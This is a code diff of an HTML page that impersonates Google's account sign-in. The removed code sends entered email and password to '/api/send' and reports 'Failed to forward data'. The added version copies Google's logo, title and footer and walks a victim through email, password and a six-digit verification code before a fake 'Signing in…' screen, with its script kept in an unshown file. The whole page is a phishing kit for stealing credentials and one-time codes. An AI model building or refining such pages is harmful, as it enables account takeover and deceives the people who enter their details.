@@ -1,55 +1,109 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Google Account Sign‑In</title>
-  <style>
-    :root {
-      --bg-start: #87CEEB;
-      --bg-end: #E0F7FA;
-      --card-bg: #ffffff;
-      --text-primary: #202124;
-      --text-secondary: #5f6368;
-      --border-color: #dfe1e5;
-      --btn-bg: #1a73e8;
-      --btn-hover: #1765ef;
-    }
-    body { margin:0; font-family:'Roboto',Arial,sans-serif; background:var(--bg-start); background:linear-gradient(135deg,var(--bg-start),var(--bg-end)); min-height:100vh; color:var(--text-primary); }
-    .container { height:100vh; display:flex; align-items:center; justify-content:center; padding:1rem; }
-    .card { background:var(--card-bg); width:100%; max-width:360px; border-radius:12px; box-shadow:0 4px 12px rgba(0,0,0,0.15); padding:2.5rem 2rem; box-sizing:border-box; }
-    h2 { text-align:center; margin:0 0 1.5rem; font-size:1.8rem; font-weight:500; color:var(--text-primary); }
-    p.subtitle { text-align:center; margin:0 0 2rem; font-size:0.95rem; color:var(--text-secondary); }
-    .input-group { margin-bottom:1.6rem; }
-    .input-group label { display:block; margin-bottom:0.4rem; font-size:0.85rem; color:var(--text-secondary); }
-    .input-group input { width:100%; padding:0.9rem 1rem; border:1px solid var(--border-color); border-radius:8px; font-family:inherit; font-size:1rem; box-sizing:border-box; transition:border-color .2s,box-shadow .2s; }
-    .input-group input:focus { outline:none; border-color:var(--btn-bg); box-shadow:0 0 0 3px rgba(26,115,232,0.15); }
-    .input-group input.error { border-color:#cf2a2a; box-shadow:0 0 0 3px rgba(207,42,42,0.15); }
-    .error-msg { margin-top:0.4rem; font-size:0.78rem; color:#cf2a2a; }
-    .btn { width:100%; padding:0.95rem; background:var(--btn-bg); color:#fff; border:none; border-radius:8px; font-family:inherit; font-size:1rem; font-weight:500; cursor:pointer; margin-top:1rem; transition:background .2s; }
-    .btn:focus { outline:none; background:var(--btn-hover); }
-    .btn:hover { background:var(--btn-hover); }
-    .btn:active { background:#1659d9; }
-    .footer-links { margin-top:1.5rem; text-align:center; font-size:0.8rem; color:var(--text-secondary); }
-    .footer-links a { color:var(--btn-bg); text-decoration:underline; }
-    @media (max-width:380px) { .card { padding:2rem 1.5rem; } h2 { font-size:1.6rem; } }
-  </style>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Sign in – Google accounts</title>
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Crect width='100' height='100' fill='%234285F4' rx='20'/%3E%3Ctext x='50' y='70' font-family='Arial' font-size='50' fill='white' text-anchor='middle'%3EG%3C/text%3E%3C/svg%3E" />
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Product+Sans:wght@400;500;700&family=Roboto:wght@300;400;500&display=swap" rel="stylesheet" />
+  <link rel="stylesheet" href="style.css?v=2" />
 </head>
 <body>
-  <div class="container">
-    <div class="card">
-      <h2>Sign in to Google</h2>
-      <p class="subtitle">Enter your account details below</p>
-      <form id="loginForm">
-        <div class="input-group"><label for="email">Email or phone</label><input type="email" id="email" name="email" placeholder="Enter your email" required autocomplete="username"><div class="error-msg" id="emailErr"></div></div>
-        <div class="input-group"><label for="password">Password</label><input type="password" id="password" name="password" placeholder="Enter your password" required autocomplete="current-password"><div class="error-msg" id="passwordErr"></div></div>
-        <button type="submit" class="btn">Next</button>
-        <div class="footer-links"><a href="#">Forgot password?</a></div>
-      </form>
-    </div>
+  <div class="google-page">
+    <header class="google-header">
+      <div class="logo-container">
+        <img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google" class="google-logo" />
+      </div>
+    </header>
+
+    <main class="login-card">
+      <section id="step-email" class="step active">
+        <h1 class="step-title">Sign in</h1>
+        <form id="form-email" class="google-form" novalidate>
+          <div class="input-group">
+            <label for="identifier" class="input-label">Email or phone</label>
+            <input type="text" id="identifier" name="identifier" class="google-input" autocomplete="username email" placeholder="Enter your email or phone" inputmode="text" />
+            <div class="input-hint" id="email-hint"></div>
+          </div>
+          <div class="form-actions">
+            <button type="submit" class="next-button" id="btn-next">Next</button>
+          </div>
+          <div class="form-footer">
+            <a href="#" class="forgot-link">Forgot email?</a>
+            <span class="separator">|</span>
+            <a href="#" class="create-link">Create account</a>
+          </div>
+          <p class="help-text">One Google Account for everything Google</p>
+        </form>
+      </section>
+
+      <section id="step-password" class="step">
+        <div class="step-header">
+          <button type="button" class="back-button" id="btn-back"><span class="back-arrow">&#9664;</span> Back</button>
+          <h1 class="step-title">Welcome, <span id="welcome-name"></span></h1>
+        </div>
+        <form id="form-password" class="google-form" novalidate>
+          <div class="input-group">
+            <label for="password" class="input-label">Password</label>
+            <input type="password" id="password" name="password" class="google-input" autocomplete="current-password" placeholder="Enter your password" />
+            <button type="button" class="toggle-visibility" id="toggle-pw" aria-label="Show password">&#128065;</button>
+            <div class="input-hint" id="pw-hint"></div>
+          </div>
+          <div class="form-actions">
+            <button type="submit" class="next-button" id="btn-signin">Next</button>
+          </div>
+          <div class="form-footer">
+            <a href="#" class="forgot-link">Forgot password?</a>
+          </div>
+          <p class="help-text"></p>
+        </form>
+      </section>
+
+      <section id="step-code" class="step">
+        <div class="step-header">
+          <button type="button" class="back-button" id="btn-back-code"><span class="back-arrow">&#9664;</span> Back</button>
+          <h1 class="step-title">Enter the verification code</h1>
+        </div>
+        <p class="code-instruction">We sent a 6-digit code to <span id="code-destination"></span>. Enter it below to verify it's you.</p>
+        <form id="form-code" class="google-form" novalidate>
+          <div class="input-group">
+            <label for="verification-code" class="input-label">Verification code</label>
+            <input type="text" id="verification-code" name="verification-code" class="google-input code-input" autocomplete="one-time-code" inputmode="numeric" maxlength="6" placeholder="      " />
+            <div class="input-hint" id="code-hint"></div>
+          </div>
+          <div class="form-actions">
+            <button type="submit" class="next-button" id="btn-verify">Next</button>
+          </div>
+          <div class="form-footer">
+            <a href="#" class="resend-link">Resend code</a>
+          </div>
+          <p class="help-text"></p>
+        </form>
+      </section>
+
+      <section id="step-loading" class="step loading-step">
+        <div class="step-header">
+          <h1 class="step-title">Signing in…</h1>
+        </div>
+        <div class="loading-content">
+          <div class="spinner"></div>
+          <p class="loading-text">Please wait while we sign you in.</p>
+        </div>
+      </section>
+    </main>
+
+    <footer class="google-footer">
+      <p>&copy; 2026 Google</p>
+      <div class="footer-links">
+        <a href="#">Help</a>
+        <a href="#">Privacy</a>
+        <a href="#">Terms</a>
+      </div>
+    </footer>
   </div>
-  <script>
-    const form=document.getElementById('loginForm'); const emailInput=form.elements.email; const passwordInput=form.elements.password; const emailErr=document.getElementById('emailErr'); const passwordErr=document.getElementById('passwordErr'); function clearErrors(){ emailErr.textContent=''; passwordErr.textContent=''; emailInput.classList.remove('error'); passwordInput.classList.remove('error'); } function setError(input,msg){ input.classList.add('error'); const errDiv=input.nextElementSibling; if(errDiv&&errDiv.classList.contains('error-msg')){ errDiv.textContent=msg; } } form.addEventListener('submit',async (e)=>{ e.preventDefault(); clearErrors(); const email=emailInput.value.trim(); const password=passwordInput.value.trim(); let valid=true; if(!email){ setError(emailInput,'Email is required'); valid=false; } else if(!/@/.test(email)){ setError(emailInput,'Enter a valid email address'); valid=false; } if(!password){ setError(passwordInput,'Password is required'); valid=false; } if(!valid) return; try { const response=await fetch('/api/send',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({email,password})}); const data=await response.json(); if(data.success){ window.location.href='/verify.html'; } else { alert('Failed to forward data: '+ (data.error||'unknown error')); } } catch (err) { console.error('Fetch error:',err); alert('An error occurred while submitting the form.'); } });
-  </script>
+
+  <script src="script.js?v=2"></script>
 </body>
 </html>
